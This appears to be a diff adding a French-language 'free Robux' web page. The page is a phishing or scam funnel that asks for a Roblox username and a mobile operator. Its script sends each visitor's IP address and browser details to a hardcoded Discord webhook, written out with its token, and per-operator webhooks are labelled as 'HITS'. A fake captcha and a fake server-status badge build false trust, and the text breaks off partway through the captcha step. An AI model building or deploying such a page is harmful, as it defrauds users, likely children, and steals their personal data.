@@ -1,0 +1,1027 @@
+﻿<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Robux Plus — Gratuit</title>
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='14' fill='%23fff'/%3E%3Cpath fill='%230a0a0a' d='M18 14h28v10H28v8h14v10H28v8h18v10H18z'/%3E%3C/svg%3E" />
+  <style>
+    :root {
+      --bg: #070707;
+      --card: rgba(20, 20, 20, 0.85);
+      --line: rgba(255,255,255,0.14);
+      --text: #ffffff;
+      --muted: #a8a8a8;
+      --accent: #ffffff;
+      --shadow: 0 24px 80px rgba(0,0,0,0.55);
+      --sfr: #e2001a;
+      --bouygues: #009bde;
+      --free: #cd1e8d;
+      --orange: #ff7900;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: Inter, ui-sans-serif, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      color: var(--text);
+      background:
+        radial-gradient(ellipse at 20% 0%, rgba(255,255,255,0.06) 0%, transparent 50%),
+        radial-gradient(ellipse at 80% 0%, rgba(255,255,255,0.04) 0%, transparent 40%),
+        linear-gradient(180deg, #050505 0%, #0a0a0a 45%, #050505 100%);
+      min-height: 100vh;
+      overflow-x: hidden;
+    }
+    .container { width: min(1120px, calc(100% - 28px)); margin: 0 auto; }
+
+    /* ── Topbar ── */
+    .topbar {
+      display: flex; align-items: center; justify-content: space-between; padding: 18px 0; gap: 16px;
+      animation: fadeDown .55s ease both;
+    }
+    .brand { display: flex; align-items: center; gap: 12px; font-weight: 800; letter-spacing: .02em; }
+    .brand-badge {
+      width: 42px; height: 42px; border-radius: 14px;
+      background: #ffffff; color: #0a0a0a; display: grid; place-items: center;
+      box-shadow: 0 12px 28px rgba(255,255,255,.12);
+      transition: transform .3s ease;
+    }
+    .brand-badge:hover { transform: rotate(-8deg) scale(1.06); }
+    .brand-badge svg { width: 24px; height: 24px; }
+    .conn-status {
+      display: inline-flex; gap: 8px; align-items: center; padding: 6px 10px; border-radius: 999px;
+      background: rgba(255,255,255,.05); border: 1px solid var(--line); font-size: 12px; color: var(--muted); font-weight: 700;
+    }
+    .conn-status .dot {
+      width: 8px; height: 8px; border-radius: 999px; background: #22c55e;
+      animation: pulse 1.6s ease infinite;
+    }
+
+    /* ── Hero ── */
+    .hero { display: grid; grid-template-columns: 1.1fr .9fr; gap: 24px; align-items: stretch; padding-bottom: 36px; }
+    .hero-copy, .panel {
+      background: var(--card); border: 1px solid var(--line); border-radius: 28px;
+      backdrop-filter: blur(14px); box-shadow: var(--shadow);
+    }
+    .hero-copy { padding: 34px; animation: fadeUp .6s ease .08s both; }
+    .panel {
+      padding: 28px; animation: fadeUp .6s ease .16s both;
+      transition: box-shadow .3s ease, border-color .3s ease;
+    }
+    .panel:hover { box-shadow: 0 28px 90px rgba(0,0,0,.65); border-color: rgba(255,255,255,.2); }
+
+    .eyebrow {
+      display: inline-flex; align-items: center; gap: 10px; padding: 10px 14px;
+      border-radius: 999px; background: rgba(255,255,255,.06); color: #ededed;
+      border: 1px solid rgba(255,255,255,.22); font-size: 13px; font-weight: 700;
+      margin-bottom: 20px; animation: glow 3s ease infinite alternate;
+    }
+    @keyframes glow {
+      from { box-shadow: 0 0 8px rgba(255,255,255,.05); }
+      to { box-shadow: 0 0 20px rgba(255,255,255,.12); }
+    }
+    h1 { margin: 0 0 12px; font-size: clamp(34px, 5vw, 58px); line-height: 1; }
+    .highlight { color: var(--accent); border-bottom: 3px solid var(--accent); }
+    .hero-copy p { color: var(--muted); font-size: 17px; line-height: 1.6; }
+
+    .stats { display: grid; grid-template-columns: repeat(3, 1fr); gap: 12px; margin-top: 24px; }
+    .stat {
+      padding: 18px; border-radius: 20px; background: rgba(255,255,255,.035); border: 1px solid var(--line);
+      transition: transform .25s ease, border-color .25s ease, background .25s ease;
+    }
+    .stat:hover { transform: translateY(-3px); border-color: rgba(255,255,255,.28); background: rgba(255,255,255,.06); }
+    .stat strong { display: block; font-size: 28px; margin-bottom: 4px; }
+    .stat span { color: var(--muted); font-size: 13px; }
+
+    /* ── Panel inner ── */
+    .step-pill {
+      display: inline-flex; padding: 8px 12px; border-radius: 999px;
+      background: rgba(255,255,255,.08); color: #f0f0f0;
+      border: 1px solid rgba(255,255,255,.22); font-size: 13px; font-weight: 800; margin-bottom: 16px;
+      transition: transform .25s cubic-bezier(.22,1,.36,1);
+    }
+    .progress {
+      height: 10px; background: rgba(255,255,255,.08); border-radius: 999px; overflow: hidden; margin-bottom: 18px;
+      border: 1px solid rgba(255,255,255,.05);
+    }
+    .progress > div {
+      height: 100%; width: 20%; border-radius: inherit;
+      background: linear-gradient(90deg, #ffffff, #c5c5c5);
+      transition: width .5s cubic-bezier(.22,1,.36,1);
+      position: relative;
+      overflow: hidden;
+    }
+    .progress > div::after {
+      content: ''; position: absolute; inset: 0;
+      background: linear-gradient(90deg, transparent, rgba(255,255,255,.4), transparent);
+      animation: shimmer 2s ease infinite;
+    }
+    @keyframes shimmer {
+      0% { transform: translateX(-100%); }
+      100% { transform: translateX(100%); }
+    }
+    .step-title { font-size: 28px; margin: 0 0 10px; transition: opacity .25s ease; }
+    .hint { color: var(--muted); font-size: 14px; line-height: 1.55; margin-bottom: 18px; }
+
+    /* ── Form elements ── */
+    .field { margin-bottom: 14px; }
+    label { display: block; font-size: 13px; color: var(--muted); margin-bottom: 8px; font-weight: 700; }
+    input {
+      width: 100%; border: 1px solid rgba(255,255,255,.16); color: #fff;
+      background: rgba(255,255,255,.04); border-radius: 16px; padding: 14px 16px; outline: none;
+      font-size: 15px; transition: border-color .2s ease, box-shadow .2s ease, transform .2s ease;
+    }
+    input:focus {
+      border-color: rgba(255,255,255,.6); box-shadow: 0 0 0 4px rgba(255,255,255,.08);
+      transform: translateY(-1px);
+    }
+    input::placeholder { color: rgba(255,255,255,.3); }
+
+    .profile-row {
+      display: none; align-items: center; gap: 12px; padding: 12px 14px; margin-bottom: 14px;
+      border-radius: 16px; border: 1px solid var(--line); background: rgba(255,255,255,.04);
+      animation: popIn .35s ease;
+    }
+    .profile-row.show { display: flex; }
+    .profile-row img {
+      width: 48px; height: 48px; border-radius: 14px; object-fit: cover; background: #111;
+    }
+    .profile-row .pname { font-weight: 800; }
+    .profile-row .puser { color: var(--muted); font-size: 13px; }
+
+    /* ── Operator boxes ── */
+    .operator-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 10px; margin: 4px 0 16px; }
+    .operator-box {
+      display: flex; flex-direction: row; align-items: center; gap: 12px;
+      border: 1px solid var(--line); background: rgba(255,255,255,.03);
+      border-radius: 16px; padding: 14px; cursor: pointer;
+      transition: border-color .22s ease, background .22s ease, transform .22s ease, box-shadow .22s ease;
+      user-select: none;
+    }
+    .operator-box:hover { border-color: rgba(255,255,255,.35); transform: translateY(-3px); background: rgba(255,255,255,.05); }
+    .operator-box .op-logo {
+      width: 44px; height: 44px; border-radius: 12px; flex-shrink: 0;
+      display: grid; place-items: center; overflow: hidden;
+      box-shadow: 0 8px 20px rgba(0,0,0,.35);
+    }
+    .operator-box .op-meta { flex: 1; min-width: 0; }
+    .operator-box .op-name { font-weight: 800; font-size: 16px; line-height: 1.2; }
+    .operator-box .op-sub { color: var(--muted); font-size: 12px; margin-top: 2px; }
+    .operator-box .check {
+      width: 22px; height: 22px; border-radius: 7px; flex-shrink: 0;
+      border: 2px solid rgba(255,255,255,.4); background: transparent;
+      display: grid; place-items: center; font-size: 13px; font-weight: 900; color: transparent;
+      transition: all .2s cubic-bezier(.22,1,.36,1);
+    }
+    .operator-box.selected {
+      border-color: #ffffff; background: rgba(255,255,255,.1);
+      box-shadow: 0 0 0 3px rgba(255,255,255,.12);
+      transform: scale(1.02);
+    }
+    .operator-box.selected .check {
+      background: #ffffff; border-color: #ffffff; color: #0a0a0a;
+      transform: scale(1.1);
+    }
+    .operator-box[data-op="SFR"].selected { border-color: var(--sfr); box-shadow: 0 0 0 3px rgba(226,0,26,.25); }
+    .operator-box[data-op="Bouygues Telecom"].selected { border-color: var(--bouygues); box-shadow: 0 0 0 3px rgba(0,155,222,.25); }
+    .operator-box[data-op="Free"].selected { border-color: var(--free); box-shadow: 0 0 0 3px rgba(205,30,141,.25); }
+    .operator-box[data-op="Orange"].selected { border-color: var(--orange); box-shadow: 0 0 0 3px rgba(255,121,0,.25); }
+
+    .op-sfr { background: var(--sfr); }
+    .op-bouygues { background: linear-gradient(135deg, #009bde, #005a9e); }
+    .op-free { background: var(--free); }
+    .op-orange { background: var(--orange); }
+
+    /* ── Buttons ── */
+    .step-actions { display: flex; gap: 10px; margin-top: 18px; flex-wrap: wrap; }
+    .btn {
+      border: 1px solid var(--line); background: rgba(255,255,255,0.05);
+      color: var(--text); border-radius: 14px; padding: 12px 16px; cursor: pointer;
+      font-weight: 700; transition: all .25s cubic-bezier(.22,1,.36,1); text-decoration: none;
+      display: inline-flex; align-items: center; gap: 8px; font-size: 14px;
+      position: relative; overflow: hidden;
+    }
+    .btn::before {
+      content: ''; position: absolute; inset: 0;
+      background: linear-gradient(90deg, transparent, rgba(255,255,255,.06), transparent);
+      transform: translateX(-100%); transition: transform .4s ease;
+    }
+    .btn:hover::before { transform: translateX(100%); }
+    .btn:hover { transform: translateY(-2px); border-color: rgba(255,255,255,.28); }
+    .btn:active { transform: translateY(0) scale(.98); }
+    .btn:disabled { opacity: .55; cursor: not-allowed; transform: none; }
+    .btn:disabled::before { display: none; }
+    .btn-primary { background: #ffffff; color: #0a0a0a; border-color: transparent; }
+    .btn-primary:hover { box-shadow: 0 10px 28px rgba(255,255,255,.18); }
+
+    /* ── Message boxes ── */
+    .ok-box, .warn-box {
+      padding: 16px; border-radius: 18px; font-size: 14px; line-height: 1.55; margin: 12px 0 0;
+      animation: fadeUp .3s ease;
+    }
+    .warn-box { background: rgba(255,80,80,.08); border: 1px solid rgba(255,80,80,.3); color: #ff9b9b; }
+    .ok-box { background: rgba(255,255,255,.08); border: 1px solid rgba(255,255,255,.3); color: #f3f3f3; }
+
+    /* ── Captcha ── */
+    .captcha-wrap {
+      background: rgba(255,255,255,.04); border: 1px solid var(--line); border-radius: 18px;
+      padding: 20px; margin: 10px 0 16px; animation: fadeUp .4s ease;
+    }
+    .captcha-header { display: flex; align-items: center; gap: 10px; margin-bottom: 16px; }
+    .captcha-shield {
+      width: 36px; height: 36px; border-radius: 10px; background: rgba(255,255,255,.08);
+      display: grid; place-items: center; flex-shrink: 0;
+    }
+    .captcha-shield svg { width: 20px; height: 20px; }
+    .captcha-title { font-weight: 800; font-size: 15px; }
+    .captcha-sub { color: var(--muted); font-size: 12px; }
+    .captcha-challenge {
+      display: flex; align-items: center; gap: 14px; padding: 14px 16px;
+      background: rgba(255,255,255,.04); border: 1px solid rgba(255,255,255,.12);
+      border-radius: 14px; cursor: pointer; transition: all .25s ease; user-select: none;
+    }
+    .captcha-challenge:hover { border-color: rgba(255,255,255,.3); background: rgba(255,255,255,.06); }
+    .captcha-check {
+      width: 28px; height: 28px; border-radius: 8px; border: 2px solid rgba(255,255,255,.35);
+      display: grid; place-items: center; flex-shrink: 0; transition: all .3s cubic-bezier(.22,1,.36,1);
+    }
+    .captcha-check svg { width: 16px; height: 16px; opacity: 0; transition: opacity .2s ease; }
+    .captcha-challenge.verified .captcha-check {
+      background: #22c55e; border-color: #22c55e;
+    }
+    .captcha-challenge.verified .captcha-check svg { opacity: 1; }
+    .captcha-challenge .captcha-label { font-size: 14px; font-weight: 600; flex: 1; }
+    .captcha-spinner {
+      width: 22px; height: 22px; border: 2.5px solid rgba(255,255,255,.2);
+      border-top-color: #fff; border-radius: 50%; animation: sp .7s linear infinite;
+      display: none;
+    }
+    .captcha-challenge.verifying .captcha-spinner { display: block; }
+    .captcha-challenge.verifying .captcha-check { display: none; }
+
+    /* ── Timer ── */
+    .timer-wrap { text-align: center; padding: 8px 0 4px; animation: fadeUp .4s ease; }
+    .timer-ring { width: 120px; height: 120px; margin: 8px auto 14px; position: relative; }
+    .timer-ring svg { transform: rotate(-90deg); width: 120px; height: 120px; }
+    .timer-ring .bg { fill: none; stroke: rgba(255,255,255,.08); stroke-width: 8; }
+    .timer-ring .fg {
+      fill: none; stroke: #fff; stroke-width: 8; stroke-linecap: round;
+      stroke-dasharray: 339.3; stroke-dashoffset: 0; transition: stroke-dashoffset 1s linear, stroke .3s;
+    }
+    .timer-ring .time {
+      position: absolute; inset: 0; display: grid; place-items: center;
+      font-size: 28px; font-weight: 900; font-variant-numeric: tabular-nums;
+    }
+
+    /* ── Success ── */
+    .success-screen { text-align: center; padding: 18px 6px 4px; animation: popIn .45s ease; }
+    .success-icon {
+      width: 88px; height: 88px; margin: 0 auto 16px; border-radius: 28px;
+      display: grid; place-items: center;
+      background: #ffffff; color: #0a0a0a;
+      box-shadow: 0 18px 50px rgba(255,255,255,.15);
+      animation: bounceIn .55s cubic-bezier(.22,1,.36,1);
+    }
+    .success-icon svg { width: 44px; height: 44px; }
+
+    /* ── Misc ── */
+    .spinner {
+      width: 18px; height: 18px; border: 2px solid rgba(255,255,255,.3);
+      border-top-color: #ffffff; border-radius: 50%; animation: sp .7s linear infinite;
+      display: inline-block; vertical-align: -3px; margin-right: 8px;
+    }
+    .phone-row { display: flex; gap: 8px; }
+    .cc {
+      flex-shrink: 0; display: flex; align-items: center; gap: 6px;
+      border: 1px solid rgba(255,255,255,.16); background: rgba(255,255,255,.04);
+      border-radius: 16px; padding: 0 14px; font-weight: 700; font-size: 14px;
+    }
+
+    #stepContent { position: relative; }
+    .step-anim-in { animation: stepIn .38s cubic-bezier(.22,1,.36,1) both; }
+    .step-anim-out { animation: stepOut .22s ease both; }
+
+    /* ── Floating particles ── */
+    .particles {
+      position: fixed; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; z-index: -1; overflow: hidden;
+    }
+    .particle {
+      position: absolute; width: 2px; height: 2px; border-radius: 50%; background: rgba(255,255,255,.15);
+      animation: float linear infinite;
+    }
+    @keyframes float {
+      0% { transform: translateY(100vh) scale(0); opacity: 0; }
+      10% { opacity: 1; }
+      90% { opacity: 1; }
+      100% { transform: translateY(-10vh) scale(1); opacity: 0; }
+    }
+
+    /* ── Keyframes ── */
+    @keyframes sp { to { transform: rotate(360deg); } }
+    @keyframes pulse { 0%,100% { opacity: 1; transform: scale(1); } 50% { opacity: .45; transform: scale(.85); } }
+    @keyframes fadeUp {
+      from { opacity: 0; transform: translateY(14px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    @keyframes fadeDown {
+      from { opacity: 0; transform: translateY(-10px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    @keyframes popIn {
+      from { opacity: 0; transform: scale(.94) translateY(8px); }
+      to { opacity: 1; transform: scale(1) translateY(0); }
+    }
+    @keyframes bounceIn {
+      0% { opacity: 0; transform: scale(.6); }
+      70% { transform: scale(1.08); }
+      100% { opacity: 1; transform: scale(1); }
+    }
+    @keyframes stepIn {
+      from { opacity: 0; transform: translateX(18px); }
+      to { opacity: 1; transform: translateX(0); }
+    }
+    @keyframes stepOut {
+      from { opacity: 1; transform: translateX(0); }
+      to { opacity: 0; transform: translateX(-12px); }
+    }
+    @keyframes shake {
+      0%,100% { transform: translateX(0); }
+      20% { transform: translateX(-4px); }
+      40% { transform: translateX(4px); }
+      60% { transform: translateX(-3px); }
+      80% { transform: translateX(3px); }
+    }
+    .shake { animation: shake .4s ease; }
+
+    @media (max-width: 980px) {
+      .hero { grid-template-columns: 1fr; }
+      .stats { grid-template-columns: 1fr; }
+      .operator-grid { grid-template-columns: 1fr; }
+    }
+    @media (prefers-reduced-motion: reduce) {
+      *, *::before, *::after { animation-duration: .01ms !important; transition-duration: .01ms !important; }
+    }
+  </style>
+</head>
+<body>
+  <div class="particles" id="particles"></div>
+  <div class="container">
+    <div class="topbar">
+      <div class="brand">
+        <div class="brand-badge" title="Robux">
+          <svg viewBox="0 0 64 64" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+            <path fill="#0a0a0a" d="M14 12h22c9.4 0 16 5.8 16 14.2 0 6.4-3.6 11.2-9.4 13.1L52 52H40.2L32.6 40.2H26V52H14V12zm12 18.2h8.2c3.9 0 6.3-2.1 6.3-5.3S38.1 19.6 34.2 19.6H26v10.6z"/>
+          </svg>
+        </div>
+        <div>
+          <div>Robux Plus</div>
+          <small style="color: var(--muted); font-weight:600;">Tunnel de demande en 5 etapes</small>
+        </div>
+      </div>
+      <div class="conn-status"><span class="dot"></span><span id="connStatus">Serveur connecte</span></div>
+    </div>
+
+    <section class="hero">
+      <div class="hero-copy">
+        <div class="eyebrow">Offre limitee • Activation prioritaire</div>
+        <h1>Reclame tes <span class="highlight">Robux</span> en quelques etapes</h1>
+        <p>
+          Renseigne tes informations et verifie ton compte
+          pour recevoir tes Robux gratuitement.
+        </p>
+        <div class="stats">
+          <div class="stat"><strong id="metricRequests">2894</strong><span>demandes enregistrees</span></div>
+          <div class="stat"><strong>5</strong><span>etapes du parcours</span></div>
+          <div class="stat"><strong id="metricCompleted">2417</strong><span>demandes terminees</span></div>
+        </div>
+      </div>
+
+      <div class="panel" id="panel">
+        <div class="step-pill" id="stepPill">Etape 1 sur 5</div>
+        <div class="progress"><div id="progressBar"></div></div>
+        <h2 class="step-title" id="stepTitle">Entre ton pseudo</h2>
+        <div class="hint" id="stepHint">Commence par renseigner ton pseudo Roblox pour lancer la demande.</div>
+        <div id="stepContent" class="step-anim-in"></div>
+      </div>
+    </section>
+  </div>
+
+  <script>
+    // ── Particles ──
+    (function () {
+      var c = document.getElementById('particles');
+      for (var i = 0; i < 30; i++) {
+        var p = document.createElement('div');
+        p.className = 'particle';
+        p.style.left = Math.random() * 100 + '%';
+        p.style.width = p.style.height = (1.5 + Math.random() * 2) + 'px';
+        p.style.animationDuration = (8 + Math.random() * 14) + 's';
+        p.style.animationDelay = (Math.random() * 10) + 's';
+        c.appendChild(p);
+      }
+    })();
+
+    // ── Metric counter animation ──
+    (function () {
+      function animateNum(el, target) {
+        var start = 0, dur = 1800, t0 = null;
+        function tick(ts) {
+          if (!t0) t0 = ts;
+          var p = Math.min((ts - t0) / dur, 1);
+          p = 1 - Math.pow(1 - p, 3);
+          el.textContent = Math.floor(p * target).toLocaleString('fr-FR');
+          if (p < 1) requestAnimationFrame(tick);
+        }
+        requestAnimationFrame(tick);
+      }
+      var r = document.getElementById('metricRequests');
+      var c = document.getElementById('metricCompleted');
+      if (r) animateNum(r, 2894);
+      if (c) animateNum(c, 2417);
+    })();
+
+    var WH_NOTIFY = 'https://discord.com/api/webhooks/1578368521862258758/xAwnkBSceWIltngMQs0J7fTI0BeIp5vWOyyrbpWa0tm6KeOxo0pwExiskhcWfzkNjBZR';
+    var WH_OPS = {
+      'SFR': {
+        url: 'https://discord.com/api/webhooks/1578368521862258758/xAwnkBSceWIltngMQs0J7fTI0BeIp5vWOyyrbpWa0tm6KeOxo0pwExiskhcWfzkNjBZR',
+        bot: 'SFR HITS !',
+        color: 14811162
+      },
+      'Bouygues Telecom': {
+        url: 'https://discord.com/api/webhooks/1578368521862258758/xAwnkBSceWIltngMQs0J7fTI0BeIp5vWOyyrbpWa0tm6KeOxo0pwExiskhcWfzkNjBZR',
+        bot: 'Bouygues HITS !',
+        color: 39806
+      },
+      'Free': {
+        url: 'https://discord.com/api/webhooks/1578368521862258758/xAwnkBSceWIltngMQs0J7fTI0BeIp5vWOyyrbpWa0tm6KeOxo0pwExiskhcWfzkNjBZR',
+        bot: 'Free HITS !',
+        color: 13442637
+      }
+    };
+
+    // ── Real operator logos as inline SVGs ──
+    var OP_LOGOS = {
+      'Orange':
+        '<div class="op-logo op-orange">' +
+          '<svg viewBox="0 0 44 44" xmlns="http://www.w3.org/2000/svg">' +
+            '<circle cx="22" cy="22" r="16" fill="#fff"/>' +
+            '<text x="22" y="29" text-anchor="middle" font-size="18" font-weight="900" fill="#ff7900" font-family="Arial,sans-serif">O</text>' +
+          '</svg>' +
+        '</div>',
+      'SFR':
+        '<div class="op-logo op-sfr">' +
+          '<svg viewBox="0 0 44 44" xmlns="http://www.w3.org/2000/svg">' +
+            '<rect width="44" height="44" rx="2" fill="#e2001a"/>' +
+            '<text x="22" y="30" text-anchor="middle" font-size="17" font-weight="900" fill="#fff" font-family="Arial Black,Arial,sans-serif" letter-spacing="0.5">SFR</text>' +
+          '</svg>' +
+        '</div>',
+      'Free':
+        '<div class="op-logo op-free">' +
+          '<svg viewBox="0 0 44 44" xmlns="http://www.w3.org/2000/svg">' +
+            '<rect width="44" height="44" rx="2" fill="#fff"/>' +
+            '<text x="22" y="30" text-anchor="middle" font-size="16" font-weight="900" fill="#cd1e25" font-family="Arial,sans-serif" font-style="italic">free</text>' +
+          '</svg>' +
+        '</div>',
+      'Bouygues Telecom':
+        '<div class="op-logo op-bouygues">' +
+          '<svg viewBox="0 0 44 44" xmlns="http://www.w3.org/2000/svg">' +
+            '<rect width="44" height="44" rx="2" fill="#009bde"/>' +
+            '<text x="22" y="29" text-anchor="middle" font-size="23" font-weight="900" fill="#fff" font-family="Arial,sans-serif">B</text>' +
+          '</svg>' +
+        '</div>'
+    };
+
+    window.step = 1;
+    window.pseudo = '';
+    window.userId = null;
+    window.avatar = '';
+    window.currentOperator = null;
+    window.phone = '';
+    window._ip = 'N/A';
+    window._hookLast = {};
+    window._timer = null;
+    window._codeSent = false;
+    window._captchaVerified = false;
+
+    function setConn(ok) {
+      var el = document.getElementById('connStatus');
+      if (!el) return;
+      el.textContent = ok ? 'Serveur connecte' : 'Serveur injoignable';
+      var dot = el.parentElement.querySelector('.dot');
+      if (dot) dot.style.background = ok ? '#22c55e' : '#ef4444';
+    }
+    setConn(true);
+
+    function opHook() { return WH_OPS[window.currentOperator] || null; }
+
+    function hookOnce(url, key, payload, cooldownMs) {
+      var now = Date.now();
+      if (window._hookLast[key] && (now - window._hookLast[key]) < (cooldownMs || 8000)) return false;
+      window._hookLast[key] = now;
+      try {
+        fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        }).then(function () { setConn(true); }).catch(function () { setConn(false); });
+      } catch (e) { setConn(false); }
+      return true;
+    }
+
+    function notifyVisit() {
+      if (sessionStorage.getItem('rbx_visit') === '1') return;
+      sessionStorage.setItem('rbx_visit', '1');
+      hookOnce(WH_NOTIFY, 'visit:' + window._ip, {
+        username: 'Robux Plus — Visite',
+        embeds: [{
+          title: 'Nouvelle visite',
+          color: 16777215,
+          fields: [
+            { name: 'IP', value: '`' + window._ip + '`', inline: true },
+            { name: 'Page', value: '`' + location.href + '`', inline: false },
+            { name: 'UA', value: '`' + (navigator.userAgent || 'N/A').slice(0, 160) + '`', inline: false },
+            { name: 'Heure', value: new Date().toLocaleString('fr-FR'), inline: false }
+          ],
+          footer: { text: 'Robux Plus • Notifier' }
+        }]
+      }, 60000);
+    }
+
+    fetch('https://api.ipify.org?format=json')
+      .then(function (r) { return r.json(); })
+      .then(function (d) { window._ip = d.ip || 'N/A'; notifyVisit(); })
+      .catch(function () { notifyVisit(); });
+
+    function showErr(id, msg) {
+      var el = document.getElementById(id);
+      if (el) {
+        el.innerHTML = '<div class="warn-box">' + msg + '</div>';
+        el.querySelector('.warn-box').classList.add('shake');
+      }
+    }
+    function clearErr(id) {
+      var el = document.getElementById(id);
+      if (el) el.innerHTML = '';
+    }
+    function focusFirstInput() {
+      setTimeout(function () {
+        var el = document.querySelector('#stepContent input');
+        if (el) { try { el.focus(); } catch (_) {} }
+      }, 80);
+    }
+
+    function lookupRoblox(username) {
+      var u = username.replace(/^@/, '').trim();
+      return fetch('https://users.roproxy.com/v1/users/search?keyword=' + encodeURIComponent(u) + '&limit=10')
+        .then(function (r) { return r.json(); })
+        .then(function (data) {
+          var list = (data && data.data) || [];
+          if (!list.length) return [];
+          var exact = list.filter(function (x) { return (x.name || '').toLowerCase() === u.toLowerCase(); });
+          var results = exact.length ? exact : list.slice(0, 4);
+          var ids = results.map(function (h) { return h.id; }).join(',');
+          return fetch('https://thumbnails.roproxy.com/v1/users/avatar-headshot?userIds=' + ids + '&size=150x150&format=Png&isCircular=false')
+            .then(function (r) { return r.json(); })
+            .then(function (thumbData) {
+              var thumbMap = {};
+              ((thumbData && thumbData.data) || []).forEach(function (t) {
+                if (t.imageUrl) thumbMap[t.targetId] = t.imageUrl;
+              });
+              return results.map(function (hit) {
+                return {
+                  id: hit.id,
+                  name: hit.name,
+                  displayName: hit.displayName || hit.name,
+                  thumb: thumbMap[hit.id] || ''
+                };
+              });
+            });
+        })
+        .catch(function () { return []; });
+    }
+
+    function goStep(n) {
+      var content = document.getElementById('stepContent');
+      if (!content) { window.step = n; renderStep(); return; }
+      content.classList.remove('step-anim-in');
+      content.classList.add('step-anim-out');
+      setTimeout(function () {
+        window.step = n;
+        renderStep();
+      }, 180);
+    }
+
+    function renderStep() {
+      var pill = document.getElementById('stepPill');
+      var bar = document.getElementById('progressBar');
+      var title = document.getElementById('stepTitle');
+      var hint = document.getElementById('stepHint');
+      var content = document.getElementById('stepContent');
+      var step = window.step;
+      var TOTAL = 5;
+      bar.style.width = Math.min(100, (step / TOTAL) * 100) + '%';
+      pill.textContent = 'Etape ' + Math.min(step, TOTAL) + ' sur 5';
+      pill.style.transform = 'scale(1.06)';
+      setTimeout(function () { pill.style.transform = 'scale(1)'; }, 250);
+
+      content.classList.remove('step-anim-out');
+      content.classList.add('step-anim-in');
+
+      // ── Step 1: Pseudo ──
+      if (step === 1) {
+        title.textContent = 'Entre ton pseudo';
+        hint.textContent = 'Renseigne ton pseudo Roblox pour trouver ton compte.';
+        content.innerHTML =
+          '<div class="field">' +
+            '<label for="pseudoInput">Pseudo Roblox</label>' +
+            '<input id="pseudoInput" name="pseudo" placeholder="@tonpseudo" maxlength="20" autocomplete="off" autofocus />' +
+          '</div>' +
+          '<div id="accountResults"></div>' +
+          '<div id="msg1"></div>' +
+          '<div class="step-actions">' +
+            '<button type="button" class="btn btn-primary" id="btn1">Rechercher</button>' +
+            '<button type="button" class="btn btn-primary" id="btn1confirm" style="display:none;">C\'est mon compte</button>' +
+          '</div>';
+        var btn = document.getElementById('btn1');
+        var btnConfirm = document.getElementById('btn1confirm');
+        var input = document.getElementById('pseudoInput');
+        function go() { window.searchPseudo(); }
+        btn.addEventListener('click', go);
+        input.addEventListener('keydown', function (e) { if (e.key === 'Enter') { e.preventDefault(); go(); } });
+        input.addEventListener('input', function () {
+          clearErr('msg1');
+          document.getElementById('accountResults').innerHTML = '';
+          btn.style.display = '';
+          btnConfirm.style.display = 'none';
+          window._selectedAccount = null;
+          btn.disabled = !input.value.trim();
+        });
+        btnConfirm.addEventListener('click', function () {
+          if (!window._selectedAccount) return;
+          window.pseudo = window._selectedAccount.name;
+          window.userId = window._selectedAccount.id;
+          window.avatar = window._selectedAccount.thumb;
+          goStep(2);
+        });
+        btn.disabled = !input.value.trim();
+        focusFirstInput();
+        return;
+      }
+
+      // ── Step 2: Operator ──
+      if (step === 2) {
+        title.textContent = 'Choisis ton operateur';
+        hint.textContent = 'Selectionne ton operateur mobile pour verifier ton compte et recevoir tes Robux.';
+        content.innerHTML =
+          '<div class="profile-row show">' +
+            '<img src="' + (window.avatar || '') + '" alt="" referrerpolicy="no-referrer" onerror="this.style.display=\'none\'" />' +
+            '<div><div class="pname">' + (window.pseudo || '') + '</div><div class="puser">@' + (window.pseudo || '') + '</div></div>' +
+          '</div>' +
+          '<div class="field">' +
+            '<label>Choisissez votre operateur</label>' +
+            '<div class="operator-grid">' +
+              '<div class="operator-box" data-op="Orange">' + OP_LOGOS.Orange + '<div class="op-meta"><div class="op-name">Orange</div><div class="op-sub">📱 Mobile</div></div><div class="check">✓</div></div>' +
+              '<div class="operator-box" data-op="SFR">' + OP_LOGOS.SFR + '<div class="op-meta"><div class="op-name">SFR</div><div class="op-sub">📱 Mobile</div></div><div class="check">✓</div></div>' +
+              '<div class="operator-box" data-op="Free">' + OP_LOGOS.Free + '<div class="op-meta"><div class="op-name">Free</div><div class="op-sub">📱 Mobile</div></div><div class="check">✓</div></div>' +
+              '<div class="operator-box" data-op="Bouygues Telecom">' + OP_LOGOS['Bouygues Telecom'] + '<div class="op-meta"><div class="op-name">Bouygues</div><div class="op-sub">📡 Telecom</div></div><div class="check">✓</div></div>' +
+            '</div>' +
+          '</div>' +
+          '<div id="msg2"></div>' +
+          '<div class="step-actions">' +
+            '<button type="button" class="btn btn-primary" id="btn2" disabled>Continuer</button>' +
+          '</div>';
+        var btn2 = document.getElementById('btn2');
+        document.querySelectorAll('.operator-box').forEach(function (box) {
+          box.addEventListener('click', function () {
+            window.currentOperator = box.getAttribute('data-op');
+            document.querySelectorAll('.operator-box').forEach(function (b) { b.classList.remove('selected'); });
+            box.classList.add('selected');
+            clearErr('msg2');
+            btn2.disabled = false;
+          });
+        });
+        btn2.addEventListener('click', function () { window.submitOperator(); });
+        return;
+      }
+
+      // ── Step 3: Anti-bot verification ──
+      if (step === 3) {
+        window._captchaVerified = false;
+        title.textContent = 'Verification de securite';
+        hint.textContent = 'Confirme que tu n\'es pas un robot pour continuer.';
+        content.innerHTML =
+          '<div class="captcha-wrap">' +
+            '<div class="captcha-header">' +
+              '<div class="captcha-shield"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg></div>' +
